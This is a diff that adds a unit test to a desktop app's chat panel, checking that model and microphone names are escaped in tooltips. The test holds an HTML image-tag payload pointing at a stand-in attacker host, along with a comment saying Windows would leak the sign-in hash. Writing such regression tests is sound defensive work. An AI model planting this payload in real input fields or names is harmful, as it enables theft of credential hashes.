@@ -458,6 +458,16 @@ def test_send_without_api_key_keeps_message(sidelight, make_capture):
     assert "needs an API key" in sidelight.panel.content.status.text()
 
 
+def test_names_from_endpoints_and_devices_are_never_markup_in_tooltips(sidelight):
+    trap = "<img src=//attacker.example/x>"  # rich text would fetch it, and Windows would send the sign-in hash
+    sidelight.panel.set_models([("ollama", trap, "x")], ("ollama", trap), {"ollama": "Ollama (local)"})
+    tip = sidelight.panel.header.model.itemData(0, Qt.ItemDataRole.ToolTipRole)
+    assert "&lt;img src=//attacker.example/x&gt;" in tip and "<img" not in tip
+    sidelight.panel.composer.set_microphone(trap)
+    for button in (sidelight.panel.composer.mic_button, sidelight.panel.composer.mic_menu_button):
+        assert "&lt;img" in button.toolTip() and "<img" not in button.toolTip()
+
+
 def test_model_menu_lists_ready_providers(sidelight):
     combo = sidelight.panel.header.model
     labels = [combo.itemText(i) for i in range(combo.count())]
